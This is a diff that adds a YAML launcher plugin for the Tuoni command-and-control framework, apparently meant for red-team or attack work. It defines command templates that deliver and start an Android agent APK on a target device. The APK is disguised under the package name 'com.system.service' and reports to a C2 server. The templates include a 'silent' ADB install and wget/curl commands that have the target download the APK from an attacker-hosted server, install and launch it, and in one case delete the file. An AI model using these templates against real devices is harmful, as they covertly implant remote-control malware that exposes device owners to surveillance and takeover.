@@ -1,0 +1,78 @@
+---
+# Tuoni Android Agent — Client Launcher Plugin
+#
+# Drop this file into: tuoni/plugins/client/
+#
+# Provides ADB-based delivery launchers for the Android agent APK.
+# Build the APK first: ./build.sh --c2 http://<TUONI_IP>:4444
+#
+name: Android Agent Launchers
+version: 1.0.0
+description: Deploy the Tuoni Android agent APK to a target device via ADB
+type: launcher
+
+launchers:
+
+  # ── ADB delivery ─────────────────────────────────────────────────────────────
+
+  - name: "ADB · install + start"
+    match:
+      type: ["EXECUTABLE", "DEBUG_EXECUTABLE"]
+      arch: ["arm64"]
+      platform: ["android"]
+    template: 'adb %%serial%% install -r "%%apkPath%%" && adb %%serial%% shell am start -n com.system.service/.MainActivity'
+    args:
+      - name: apkPath
+        description: "Local path to agent.apk (built with ./build.sh --c2 <url>)"
+      - name: serial
+        description: "ADB device serial (leave blank for single connected device)"
+        jsFn: |
+          argumentsPluginInterface['serial'] ? `-s ${argumentsPluginInterface['serial']}` : "";
+
+  - name: "ADB · install + start (silent)"
+    match:
+      type: ["EXECUTABLE", "DEBUG_EXECUTABLE"]
+      arch: ["arm64"]
+      platform: ["android"]
+    template: 'adb %%serial%% install -r "%%apkPath%%" 2>/dev/null && adb %%serial%% shell am start -n com.system.service/.MainActivity 2>/dev/null; echo done'
+    args:
+      - name: apkPath
+        description: "Local path to agent.apk"
+      - name: serial
+        description: "ADB device serial (leave blank for single device)"
+        jsFn: |
+          argumentsPluginInterface['serial'] ? `-s ${argumentsPluginInterface['serial']}` : "";
+
+  - name: "ADB · uninstall"
+    match:
+      type: ["EXECUTABLE", "DEBUG_EXECUTABLE"]
+      arch: ["arm64"]
+      platform: ["android"]
+    template: 'adb %%serial%% uninstall com.system.service'
+    args:
+      - name: serial
+        description: "ADB device serial (leave blank for single device)"
+        jsFn: |
+          argumentsPluginInterface['serial'] ? `-s ${argumentsPluginInterface['serial']}` : "";
+
+  # ── HTTP delivery (target fetches APK itself) ─────────────────────────────
+
+  - name: "HTTP · wget → am start"
+    match:
+      type: ["EXECUTABLE", "DEBUG_EXECUTABLE"]
+      arch: ["arm64"]
+      platform: ["android"]
+    template: 'wget -q "%%apkServerUrl%%/agent.apk" -O /data/local/tmp/svc.apk && pm install -r /data/local/tmp/svc.apk && am start -n com.system.service/.MainActivity && rm /data/local/tmp/svc.apk'
+    args:
+      - name: apkServerUrl
+        description: "HTTP server hosting agent.apk (e.g. http://192.168.1.100:8000)"
+
+  - name: "HTTP · curl → pm install"
+    match:
+      type: ["EXECUTABLE", "DEBUG_EXECUTABLE"]
+      arch: ["arm64"]
+      platform: ["android"]
+    template: 'curl -s "%%apkServerUrl%%/agent.apk" -o /data/local/tmp/svc.apk && pm install -r /data/local/tmp/svc.apk && am start -n com.system.service/.MainActivity'
+    args:
+      - name: apkServerUrl
+        description: "HTTP server hosting agent.apk (e.g. http://192.168.1.100:8000)"
